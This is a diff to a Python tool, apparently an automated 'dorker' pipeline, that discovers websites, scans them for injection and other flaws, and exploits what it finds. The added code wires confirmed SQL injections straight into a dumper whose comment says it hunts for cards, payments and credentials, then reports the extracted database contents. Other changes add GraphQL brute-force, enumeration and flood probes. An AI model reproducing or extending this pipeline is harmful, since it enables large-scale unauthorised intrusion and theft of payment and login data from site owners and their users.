@@ -959,7 +959,17 @@ class MadyDorkerPipeline:
         # v5.0 Scanners
         self.xxe_scanner = XXEScanner(timeout=getattr(self.config, 'timeout', 15)) if HAS_XXE and getattr(self.config, 'xxe_enabled', True) else None
         self.jwt_scanner = JWTScanner(timeout=getattr(self.config, 'timeout', 15)) if HAS_JWT and getattr(self.config, 'jwt_enabled', True) else None
-        self.graphql_scanner = GraphQLScanner(timeout=getattr(self.config, 'timeout', 15)) if HAS_GRAPHQL and getattr(self.config, 'graphql_enabled', True) else None
+        self.graphql_scanner = GraphQLScanner(
+            timeout=getattr(self.config, 'timeout', 15),
+            check_mutation_rate_limit=getattr(self.config, 'graphql_check_mutation_rate_limit', True),
+            check_email_enumeration=getattr(self.config, 'graphql_check_email_enumeration', True),
+            check_auth_bruteforce=getattr(self.config, 'graphql_check_auth_bruteforce', True),
+            check_unauth_creation=getattr(self.config, 'graphql_check_unauth_creation', True),
+            check_mutation_flood=getattr(self.config, 'graphql_check_mutation_flood', True),
+            probe_burst_rate_limit=getattr(self.config, 'graphql_probe_burst_rate_limit', 8),
+            probe_burst_auth=getattr(self.config, 'graphql_probe_burst_auth', 8),
+            probe_burst_flood=getattr(self.config, 'graphql_probe_burst_flood', 6),
+        ) if HAS_GRAPHQL and getattr(self.config, 'graphql_enabled', True) else None
         self.deser_scanner = DeserScanner(timeout=getattr(self.config, 'timeout', 15)) if HAS_DESER and getattr(self.config, 'deser_enabled', True) else None
         self.prototype_scanner = PrototypePollutionScanner(config=self.config) if HAS_PROTOTYPE and getattr(self.config, 'prototype_enabled', True) else None
         self.smuggling_scanner = RequestSmugglingScanner(timeout=getattr(self.config, 'timeout', 15)) if HAS_SMUGGLING and getattr(self.config, 'smuggling_enabled', True) else None
@@ -2190,7 +2200,7 @@ class MadyDorkerPipeline:
                 pass  # Fall back to default threaded resolver
 
             self._shared_session = _aio.ClientSession(
-                timeout=_aio.ClientTimeout(total=60),  # General purpose timeout (not validation_timeout which is too short)
+                timeout=_aio.ClientTimeout(total=30, connect=10, sock_connect=10, sock_read=20),  # v15: 60s→30s total, added per-stage timeouts
                 connector=_aio.TCPConnector(
                     ssl=False,
                     limit=2000,           # v10h.2: cap at 2000 (was 0/unlimited) prevents FD exhaustion
@@ -2268,6 +2278,10 @@ class MadyDorkerPipeline:
         self.urls_scanned += 1
         self.reporter.stats.urls_scanned += 1
         _processing_succeeded = False  # Set True only when pipeline completes
+        
+        # v15: Track URL processing time for slowdown detection
+        import time as _time_tracking
+        _url_start_time = _time_tracking.monotonic()
 
         import aiohttp
 
@@ -4710,7 +4724,60 @@ class MadyDorkerPipeline:
                         except Exception as e:
                             logger.debug(f"OOB SQLi test failed: {e}")
 
-                    # Step 9: Enhanced Union Dumping for non-MySQL DBMS (v3.12)
+                    # Step 9a: MySQL/Error-Based SQLi Data Extraction (v15 fix - was missing!)
+                    if self.dumper and result and isinstance(result, dict) and result.get("sqli"):
+                        sqli_list = result.get("sqli", [])
+                        if sqli_list and isinstance(sqli_list, list):
+                            for sqli_entry in sqli_list:
+                                if not isinstance(sqli_entry, dict):
+                                    continue
+                                dbms = sqli_entry.get("dbms", "").lower()
+                                inj_type = sqli_entry.get("type", "").lower()
+                                # Call dumper for MySQL and error-based SQLi extraction
+                                if dbms == "mysql" or inj_type in ("error", "time-based", "boolean"):
+                                    try:
+                                        # Convert SQLi result dict back to SQLiResult object for dumper
+                                        source_url = sqli_entry.get("source_url") or url
+                                        if not source_url:
+                                            continue
+                                        from sqli_scanner import SQLiResult as SQLiScalarResult
+                                        sqli_obj = SQLiScalarResult(
+                                            url=source_url,
+                                            parameter=sqli_entry.get("param", ""),
+                                            injection_type=inj_type,
+                                            dbms=dbms or "mysql",
+                                            injection_point=sqli_entry.get("injection_point", "url"),
+                                            payload_used=sqli_entry.get("payload", ""),
+                                        )
+                                        # Try targeted dump first (looks for cards, payments, credentials)
+                                        extracted = await self.dumper.targeted_dump(sqli_obj, session=session)
+                                        if extracted and hasattr(extracted, 'total_rows') and extracted.total_rows > 0:
+                                            result["dumps"].append(
+                                                {
+                                                    "type": f"{inj_type}_extract",
+                                                    "dbms": extracted.dbms or "mysql",
+                                                    "tables_found": len(extracted.tables) if extracted.tables else 0,
+                                                    "rows_extracted": extracted.total_rows,
+                                                    "database": extracted.database or "unknown",
+                                                    "extraction_method": inj_type,
+                                                }
+                                            )
+                                            if self.reporter:
+                                                try:
+                                                    await self.reporter.report_data_dump(
+                                                        source_url,
+                                                        extracted.dbms or "mysql",
+                                                        extracted.database or "unknown",
+                                                        extracted.tables or {},  
+                                                        {t: len(rows) for t, rows in (extracted.data or {}).items()},
+                                                        extracted.data or {},
+                                                    )
+                                                except Exception as report_err:
+                                                    logger.debug(f"Failed to report extraction: {report_err}")
+                                    except Exception as e:
+                                        logger.debug(f"MySQL/Error-based SQLi extraction failed: {e}")
+
+                    # Step 9b: Enhanced Union Dumping for non-MySQL DBMS (v3.12)
                     if self.union_dumper and result.get("sqli"):
                         for sqli_entry in result["sqli"]:
                             dbms = sqli_entry.get("dbms", "").lower()
@@ -5119,6 +5186,13 @@ class MadyDorkerPipeline:
             # Only mark URL/domain as processed if the pipeline actually completed.
             # This ensures failed/timed-out URLs remain eligible for retry.
             try:
+                # v15: Track domain slowness — if this URL took too long, mark domain as slow
+                _url_elapsed = _time_tracking.monotonic() - _url_start_time
+                if _url_elapsed > 45:  # Took > 45s — very slow, likely to timeout next time
+                    if domain not in self._domain_timeout_cooldown:
+                        logger.warning(f"[SlowDomain] {domain} took {_url_elapsed:.1f}s — adding 30m cooldown")
+                        self._domain_timeout_cooldown[domain] = _time_tracking.monotonic() + 1800
+                
                 if _processing_succeeded:
                     self.seen_domains.add(domain)
                     self.db.add_seen_domain(domain)
